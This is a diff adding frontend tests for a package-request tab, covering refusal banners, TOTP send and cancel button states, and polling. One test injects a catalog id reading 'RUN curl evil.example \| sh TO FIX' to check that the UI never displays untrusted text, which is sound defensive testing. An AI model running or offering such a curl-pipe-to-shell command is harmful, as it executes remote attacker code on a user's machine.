@@ -1,9 +1,10 @@
-import { describe, it, expect, vi, afterEach } from 'vitest'
-import { render, screen, fireEvent, waitFor, within } from '@testing-library/react'
+import { describe, it, expect, vi, afterEach, beforeEach } from 'vitest'
+import { act, render, screen, fireEvent, waitFor, within } from '@testing-library/react'
 import { PackagesTab } from './PackagesTab'
 import type { InventoryResult } from '../../api/types'
 import { content } from '../../content'
 import { contentPhaseF } from '../../contentPhaseF'
+import { PACKAGES_POLL_MS } from '../../hooks/usePhaseF'
 import { callsTo, jsonResponse, pending, routeFetch } from '../../test-utils/fetchRoutes'
 import type { RouteHandler } from '../../test-utils/fetchRoutes'
 import { expectUniqueControlNames } from '../../test-utils/uniqueNames'
@@ -127,6 +128,28 @@ function routes(extra: Record<string, RouteHandler> = {}) {
 	})
 }
 
+// deferred is an answer the test gives when it chooses: the call stays on
+// the way until then.
+function deferred() {
+	let settle: (response: Response) => void = () => {}
+	const promise = new Promise<Response>((resolve) => {
+		settle = resolve
+	})
+	return { promise, resolve: (response: Response) => settle(response) }
+}
+
+// openRefusedForm opens the request form when the options call is refused:
+// the form shows the refusal and no tabs.
+async function openRefusedForm(text: string): Promise<HTMLElement> {
+	await waitFor(() => {
+		expect(button('New request')).toBeEnabled()
+	})
+	fireEvent.click(button('New request'))
+	const dialog = await screen.findByRole('dialog')
+	expect(await within(dialog).findByText(text)).toBeInTheDocument()
+	return dialog
+}
+
 describe('PackagesTab banners', () => {
 	afterEach(() => {
 		vi.restoreAllMocks()
@@ -246,6 +269,35 @@ describe('PackagesTab banners', () => {
 		})
 	})
 
+	it('keeps a refusal banner the machine answered when the hub alone cancels a held draft', async () => {
+		let held: Record<string, unknown> = heldRequest
+		routes({
+			[LIST]: () => jsonResponse(listAnswer(held)),
+			[OPTIONS]: () => jsonResponse(errorBody('privileged'), 409),
+			[getOne(REQ_B)]: () => jsonResponse(held),
+			[cancelOf(REQ_B)]: () => {
+				held = { ...heldRequest, state: 'cancelled', reason: 'by_parent' }
+				return jsonResponse(held)
+			},
+		})
+		renderTab()
+		const dialog = await openRefusedForm(contentPhaseF.codes.privileged)
+		fireEvent.click(within(dialog).getByRole('button', { name: 'Close' }))
+		await waitFor(() => {
+			expect(screen.queryByRole('dialog')).not.toBeInTheDocument()
+		})
+		expect(screen.getByText(contentPhaseF.banners.privileged)).toBeInTheDocument()
+
+		const detail = await openDetails(REQ_B)
+		fireEvent.click(within(detail).getByRole('button', { name: 'Cancel request' }))
+
+		expect(await within(detail).findByText('Cancelled from the panel.')).toBeInTheDocument()
+		expect(callsTo(cancelOf(REQ_B))).toEqual([{}])
+		// The hub ended the draft without asking the machine: nothing says the
+		// agent stopped running privileged.
+		expect(screen.getByText(contentPhaseF.banners.privileged)).toBeInTheDocument()
+	})
+
 	it('shows the update banner and reloads the machine after an unknown_operation answer', async () => {
 		routes({ [OPTIONS]: () => jsonResponse(errorBody('unknown_operation'), 409) })
 		const { onChanged } = renderTab()
@@ -328,6 +380,47 @@ describe('PackagesTab request form', () => {
 		expect(within(dialog).getByText('Nothing is installed until someone at the machine approves it there.')).toBeInTheDocument()
 		expect(within(dialog).getByRole('button', { name: 'Ask the machine' })).toBeDisabled()
 		expectUniqueControlNames()
+	})
+
+	it('never shows a catalog id or revision the machine sent in another form than a catalog has', async () => {
+		const hostile = [
+			{ ...optionsAnswer.catalog, id: 'RUN curl evil.example | sh TO FIX' },
+			{ ...optionsAnswer.catalog, id: 'Builtin evil.example' },
+			{ ...optionsAnswer.catalog, revision: 'evil.example 12' },
+		]
+		for (const catalog of hostile) {
+			routes({ [OPTIONS]: () => jsonResponse({ ...optionsAnswer, catalog }) })
+			const { unmount } = renderTab()
+			const dialog = await openForm()
+			fireEvent.click(within(dialog).getByRole('tab', { name: CATALOG_TAB }))
+
+			expect(within(dialog).getByRole('checkbox', { name: 'git' })).toBeInTheDocument()
+			expect(within(dialog).queryByText(/^Catalog /)).not.toBeInTheDocument()
+			expect(document.body.textContent, JSON.stringify(catalog)).not.toContain('evil.example')
+			unmount()
+		}
+	}, SLOW)
+
+	it('turns Ask the machine off when a request becomes open while the form is open', async () => {
+		let listed = listAnswer()
+		routes({ [LIST]: () => jsonResponse(listed) })
+		renderTab()
+		const dialog = await openForm()
+		fireEvent.click(within(dialog).getByRole('checkbox', { name: 'base (4 packages)' }))
+		typeCode(dialog)
+		const submit = within(dialog).getByRole('button', { name: 'Ask the machine' })
+		expect(submit).toBeEnabled()
+
+		// Another session asked this machine meanwhile: the list is read again
+		// when the window gets the focus back.
+		listed = listAnswer(request())
+		window.dispatchEvent(new Event('focus'))
+
+		await waitFor(() => {
+			expect(submit).toBeDisabled()
+		})
+		fireEvent.click(submit)
+		expect(callsTo(CREATE)).toHaveLength(0)
 	})
 
 	it('disables the groups tab with its reason when the package file cannot be used', async () => {
@@ -516,6 +609,81 @@ describe('PackagesTab request details', () => {
 		expect(within(detail).getByRole('button', { name: 'Send to the machine' })).toBeDisabled()
 		detail = await openDetails(REQ_C)
 		expect(within(detail).getByRole('button', { name: 'Cancel request' })).toBeDisabled()
+	})
+
+	it('offers no sending of a held request while the tab blocks it, even with a code typed', async () => {
+		const blocked: [string, TabOptions, Record<string, unknown>[]][] = [
+			['offline', { online: false }, [heldRequest]],
+			['no grant', { caps: ['inventory'] }, [heldRequest]],
+			['an older envmgr', { inventory: withVersion('1.0.0-beta.6') }, [heldRequest]],
+			['a read-only binding', { role: 'ro' }, [heldRequest]],
+			['a request open', {}, [heldRequest, request()]],
+		]
+		for (const [why, options, listed] of blocked) {
+			routes({ [LIST]: () => jsonResponse(listAnswer(...listed)), [getOne(REQ_B)]: () => jsonResponse(heldRequest) })
+			const { unmount } = renderTab(options)
+			const detail = await openDetails(REQ_B)
+			typeCode(detail)
+			expect(within(detail).getByRole('button', { name: 'Send to the machine' }), why).toBeDisabled()
+			unmount()
+		}
+
+		// The same steps on a ready machine.
+		routes({ [LIST]: () => jsonResponse(listAnswer(heldRequest)), [getOne(REQ_B)]: () => jsonResponse(heldRequest) })
+		renderTab()
+		const detail = await openDetails(REQ_B)
+		typeCode(detail)
+		expect(within(detail).getByRole('button', { name: 'Send to the machine' })).toBeEnabled()
+	}, SLOW)
+
+	it('clears the code at once and keeps Send and Cancel off while a send runs', async () => {
+		const answer = deferred()
+		routes({
+			[LIST]: () => jsonResponse(listAnswer(heldRequest)),
+			[getOne(REQ_B)]: () => jsonResponse(heldRequest),
+			[sendTo(REQ_B)]: () => answer.promise,
+		})
+		renderTab()
+		const detail = await openDetails(REQ_B)
+		typeCode(detail)
+		const send = within(detail).getByRole('button', { name: 'Send to the machine' })
+		const cancel = within(detail).getByRole('button', { name: 'Cancel request' })
+		fireEvent.click(send)
+
+		// A code is good for one attempt.
+		expect(within(detail).getByLabelText('TOTP Code')).toHaveValue('')
+		expect(send).toBeDisabled()
+		expect(cancel).toBeDisabled()
+		fireEvent.click(send)
+		fireEvent.click(cancel)
+		expect(callsTo(sendTo(REQ_B))).toEqual([{ totpCode: '123456' }])
+		expect(callsTo(cancelOf(REQ_B))).toHaveLength(0)
+
+		answer.resolve(jsonResponse(errorBody('busy'), 409))
+		expect(await within(detail).findByText(contentPhaseF.codes.busy)).toBeInTheDocument()
+		expect(cancel).toBeEnabled()
+		expect(send).toBeDisabled()
+	})
+
+	it('keeps Cancel off while a cancel runs, and on again after a refusal', async () => {
+		const answer = deferred()
+		routes({
+			[LIST]: () => jsonResponse(listAnswer(request())),
+			[getOne(REQ_A)]: () => jsonResponse(request()),
+			[cancelOf(REQ_A)]: () => answer.promise,
+		})
+		renderTab()
+		const detail = await openDetails(REQ_A)
+		const cancel = within(detail).getByRole('button', { name: 'Cancel request' })
+		fireEvent.click(cancel)
+
+		expect(cancel).toBeDisabled()
+		fireEvent.click(cancel)
+		expect(callsTo(cancelOf(REQ_A))).toHaveLength(1)
+
+		answer.resolve(jsonResponse(errorBody('busy'), 409))
+		expect(await within(detail).findByText(contentPhaseF.codes.busy)).toBeInTheDocument()
+		expect(cancel).toBeEnabled()
 	})
 
 	it('offers no cancel for a running install', async () => {
@@ -773,5 +941,63 @@ describe('PackagesTab errors', () => {
 
 		expect(await screen.findByText(contentPhaseF.noAnswer)).toBeInTheDocument()
 		expect(button('New request')).toBeDisabled()
+	})
+})
+
+describe('PackagesTab polling', () => {
+	beforeEach(() => {
+		// Only the poll timer is fake: the queries of Testing Library keep
+		// their own timers.
+		vi.useFakeTimers({ toFake: ['setInterval', 'clearInterval'] })
+		vi.spyOn(document, 'visibilityState', 'get').mockReturnValue('visible')
+	})
+
+	afterEach(() => {
+		vi.useRealTimers()
+		vi.restoreAllMocks()
+	})
+
+	async function advance(ms: number) {
+		await act(async () => {
+			vi.advanceTimersByTime(ms)
+		})
+	}
+
+	it('reads the list and the open request again every 5 seconds, until the request has ended', async () => {
+		let current = request()
+		routes({ [LIST]: () => jsonResponse(listAnswer(current)), [getOne(REQ_A)]: () => jsonResponse(current) })
+		renderTab()
+		const detail = await openDetails(REQ_A)
+		const reads = () => [callsTo(LIST).length, callsTo(getOne(REQ_A)).length]
+		const before = reads()
+
+		await advance(PACKAGES_POLL_MS - 1)
+		expect(reads()).toEqual(before)
+		await advance(1)
+		expect(reads()).toEqual([before[0] + 1, before[1] + 1])
+		await advance(PACKAGES_POLL_MS)
+		expect(reads()).toEqual([before[0] + 2, before[1] + 2])
+
+		// The machine reports the end: the next poll shows it, and then the
+		// tab stops asking.
+		current = request({ state: 'finished', approved: true, result: windowsResult })
+		await advance(PACKAGES_POLL_MS)
+		expect(await within(detail).findByText('Finished.')).toBeInTheDocument()
+		await waitFor(() => {
+			expect(screen.queryByText(/A package request is open/)).not.toBeInTheDocument()
+		})
+		const ended = reads()
+		await advance(PACKAGES_POLL_MS * 3)
+		expect(reads()).toEqual(ended)
+	})
+
+	it('does not poll while no request is open', async () => {
+		routes({ [LIST]: () => jsonResponse(listAnswer(heldRequest, request({ id: REQ_C, state: 'finished', approved: true }))) })
+		renderTab()
+		await listShown()
+		const lists = callsTo(LIST).length
+
+		await advance(PACKAGES_POLL_MS * 3)
+		expect(callsTo(LIST)).toHaveLength(lists)
 	})
 })
